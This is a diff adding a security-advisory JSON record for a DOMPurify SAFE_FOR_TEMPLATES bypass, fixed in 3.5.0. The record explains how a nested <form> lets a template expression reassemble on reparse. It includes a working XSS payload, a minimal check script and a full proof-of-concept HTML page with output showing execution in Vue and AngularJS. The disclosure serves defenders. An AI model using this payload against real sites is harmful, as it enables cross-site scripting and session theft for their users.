@@ -1,0 +1,62 @@
+{
+  "Severity": "HIGH",
+  "UpdatedAt": "2026-12-03T23:56:53Z",
+  "Package": {
+    "Ecosystem": "NPM",
+    "Name": "dompurify"
+  },
+  "Advisory": {
+    "DatabaseId": 547436,
+    "Id": "GSA_kwCzR0hTQS1ocnh3LWpqajYtMmcyas4ACFps",
+    "GhsaId": "GHSA-hrxw-jjj6-2g2j",
+    "References": [
+      {
+        "Url": "https://github.com/cure53/DOMPurify/security/advisories/GHSA-hrxw-jjj6-2g2j"
+      },
+      {
+        "Url": "https://nvd.nist.gov/vuln/detail/CVE-2026-144292"
+      },
+      {
+        "Url": "https://github.com/cure53/DOMPurify/pull/1744"
+      },
+      {
+        "Url": "https://github.com/cure53/DOMPurify/commit/d05b24333a25f6f2e949493749523563f15230e2"
+      },
+      {
+        "Url": "https://github.com/cure53/DOMPurify/releases/tag/3.5.0"
+      },
+      {
+        "Url": "https://github.com/advisories/GHSA-hrxw-jjj6-2g2j"
+      }
+    ],
+    "Identifiers": [
+      {
+        "Type": "GHSA",
+        "Value": "GHSA-hrxw-jjj6-2g2j"
+      },
+      {
+        "Type": "CVE",
+        "Value": "CVE-2026-144292"
+      }
+    ],
+    "Description": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.18 returns a string that contains no `{{` or `}}`, yet becomes a live `{{…}}` expression as soon as it is assigned to `innerHTML`. A template engine that compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option used for its documented purpose.\n\nReproduced on DOMPurify 3.4.18 (npm `latest`) in Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case is still scrubbed correctly, so this is a gap in the existing protection.\n\n### Details\n\nSAFE_FOR_TEMPLATES is enforced in two places in `src/purify.ts`, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (around line 2122):\n\n   ```ts\n   /* Sanitize element content to be template-safe */\n   if (SAFE_FOR_TEMPLATES \u0026\u0026 currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. After serialization, a tree scrub that only runs when the serialized output contains a marker (around line 2872):\n\n   ```ts\n   if (\n     SAFE_FOR_TEMPLATES \u0026\u0026\n     regExpTest(EXPRESSIONS.TMPL_MARKER_SERIALIZED, serializedHTML)\n   ) {\n     _scrubOwnCharacterData(body);\n     serializedHTML = WHOLE_DOCUMENT ? body.outerHTML : body.innerHTML;\n   }\n   ```\n\n   with `TMPL_MARKER_SERIALIZED = /{{|}}|\\${|\u003c%|%\u003e|\u0026lt;%|%\u0026gt;/` in `src/regexp.ts`.\n\nInput:\n\n```html\n\u003cform\u003e\u003cdiv\u003e{\u003c/form\u003e\u003cform\u003e{constructor.constructor('alert(1)')()}\u003c/form\u003e}\n```\n\nStep 1, first parse (inside DOMPurify). `\u003c/form\u003e` clears the parser's form element pointer while the `\u003cdiv\u003e` is still open, so the second `\u003cform\u003e` is accepted as a child of the `\u003cdiv\u003e`. The tree has three separate text nodes, `{`, `{…}` and `}`, with an element between them. No single text node contains `{{` or `}}`, so the per-node scrub does nothing.\n\nStep 2, serialization:\n\n```html\n\u003cform\u003e\u003cdiv\u003e{\u003cform\u003e{constructor.constructor('alert(1)')()}\u003c/form\u003e}\u003c/div\u003e\u003c/form\u003e\n```\n\nThe string contains no `{{` or `}}` (a `\u003cform\u003e` tag sits between the braces), so `TMPL_MARKER_SERIALIZED` does not match and the post-serialization scrub is skipped. Even if it ran, it works on the same tree, where the fragments are separate text nodes.\n\nStep 3, second parse (in the consumer). When this string is assigned to `innerHTML`, the HTML parser ignores the inner `\u003cform\u003e` start tag because a form is already open. The three fragments become adjacent and merge into one text node:\n\n```\n{{constructor.constructor('alert(1)')()}}\n```\n\nRoot cause: the guarantee is checked on DOMPurify's own tree and on the serialized string, but the output is not stable under a second parse. A nested `\u003cform\u003e` is a case where serialize-then-parse changes which text nodes are adjacent.\n\nSuggested direction:\n\n- After serialization, parse the output once more and run the text-node scrub on that tree, repeating until stable; or\n- under SAFE_FOR_TEMPLATES, remove a `\u003cform\u003e` nested inside another `\u003cform\u003e`, since it cannot survive a reparse; or\n- treat a lone `{` / `}` at a text-node boundary as unsafe when the neighbouring text across an element boundary starts or ends with a brace.\n\nA regression test for this shape would be worth adding; the current suite has none.\n\n### Proof of concept\n\nTested with DOMPurify 3.4.18 (npm `latest`), Vue 3.5.45 and AngularJS 1.8.3 on Chromium 156, Firefox 157 and WebKit 27.2.\n\nConfiguration: `{ SAFE_FOR_TEMPLATES: true }`, nothing else.\n\nMinimal check:\n\n```js\nconst clean = DOMPurify.sanitize(\n  \"\u003cform\u003e\u003cdiv\u003e{\u003c/form\u003e\u003cform\u003e{constructor.constructor('alert(1)')()}\u003c/form\u003e}\",\n  { SAFE_FOR_TEMPLATES: true }\n);\n// clean === \"\u003cform\u003e\u003cdiv\u003e{\u003cform\u003e{constructor.constructor('alert(1)')()}\u003c/form\u003e}\u003c/div\u003e\u003c/form\u003e\"\n\nconst div = document.createElement('div');\ndiv.innerHTML = clean;\n// div.textContent === \"{{constructor.constructor('alert(1)')()}}\"  (single text node)\n```\n\nEnd-to-end: save as `poc.html` and open it in a browser.\n\n```html\n\u003c!doctype html\u003e\n\u003cmeta charset=\"utf-8\"\u003e\n\u003cscript src=\"https://unpkg.com/dompurify@3.4.18/dist/purify.js\"\u003e\u003c/script\u003e\n\u003cscript src=\"https://unpkg.com/vue@3.5.45/dist/vue.global.prod.js\"\u003e\u003c/script\u003e\n\u003cscript src=\"https://unpkg.com/angular@1.8.3/angular.min.js\"\u003e\u003c/script\u003e\n\u003cdiv id=\"vue-host\"\u003e\u003cdiv class=\"comment\"\u003e\u003c/div\u003e\u003c/div\u003e\n\u003cdiv id=\"ng-host\"\u003e\u003cdiv class=\"comment\"\u003e\u003c/div\u003e\u003c/div\u003e\n\u003cpre id=\"log\"\u003e\u003c/pre\u003e\n\u003cscript\u003e\n  const log = (m) =\u003e (document.getElementById('log').textContent += m + '\\n');\n  window.xss = (tag) =\u003e log('EXECUTED: ' + tag);\n  const cfg = { SAFE_FOR_TEMPLATES: true };\n  const wrap = (expr) =\u003e `\u003cform\u003e\u003cdiv\u003e{\u003c/form\u003e\u003cform\u003e{${expr}}\u003c/form\u003e}`;\n  log('DOMPurify ' + DOMPurify.version);\n\n  // Vue 3 (in-DOM template)\n  const cleanVue = DOMPurify.sanitize(wrap(`$emit.constructor('xss(\"vue\")')()`), cfg);\n  log('vue clean: ' + cleanVue);\n  document.querySelector('#vue-host .comment').innerHTML = cleanVue;\n  Vue.createApp({}).mount('#vue-host');\n\n  // AngularJS 1.8.3\n  const cleanNg = DOMPurify.sanitize(wrap(`constructor.constructor('xss(\"ng\")')()`), cfg);\n  log('ng clean : ' + cleanNg);\n  document.querySelector('#ng-host .comment').innerHTML = cleanNg;\n  angular.bootstrap(document.getElementById('ng-host'), []);\n\u003c/script\u003e\n```\n\nExpected: the sanitized strings contain no live expression and nothing executes.\n\nActual, identical in all three browsers:\n\n```\nDOMPurify 3.4.18\nvue clean: \u003cform\u003e\u003cdiv\u003e{\u003cform\u003e{$emit.constructor('xss(\"vue\")')()}\u003c/form\u003e}\u003c/div\u003e\u003c/form\u003e\nEXECUTED: vue\nng clean : \u003cform\u003e\u003cdiv\u003e{\u003cform\u003e{constructor.constructor('xss(\"ng\")')()}\u003c/form\u003e}\u003c/div\u003e\u003c/form\u003e\nEXECUTED: ng\n```\n\nControl, same config: `\u003cp\u003e{{constructor.constructor('alert(1)')()}}\u003c/p\u003e` returns `\u003cp\u003e \u003c/p\u003e`.\n\nServer-side: with DOMPurify 3.4.18 on jsdom 27.0.1, the payload returns the same string, and parsing that string yields a single text node `{{constructor.constructor('alert(1)')()}}`.\n\n### Impact\n\nCross-site scripting through client-side template.\n\nAn attacker who can submit markup (a comment, a profile field, a rich-text message) gets arbitrary JavaScript execution in the page's origin for every user who views it: session theft, actions on behalf of the victim, and content manipulation.",
+    "Origin": "UNSPECIFIED",
+    "PublishedAt": "2026-12-03T23:56:52Z",
+    "Severity": "HIGH",
+    "Summary": "DOMPurify SAFE_FOR_TEMPLATES bypass: nested \u003cform\u003e makes a template expression reassemble when sanitized output is reparsed",
+    "UpdatedAt": "2026-12-03T23:56:53Z",
+    "WithdrawnAt": "",
+    "CVSS": {
+      "Score": 0,
+      "VectorString": ""
+    }
+  },
+  "Versions": [
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "3.5.0"
+      },
+      "VulnerableVersionRange": "\u003c 3.5.0"
+    }
+  ]
+}
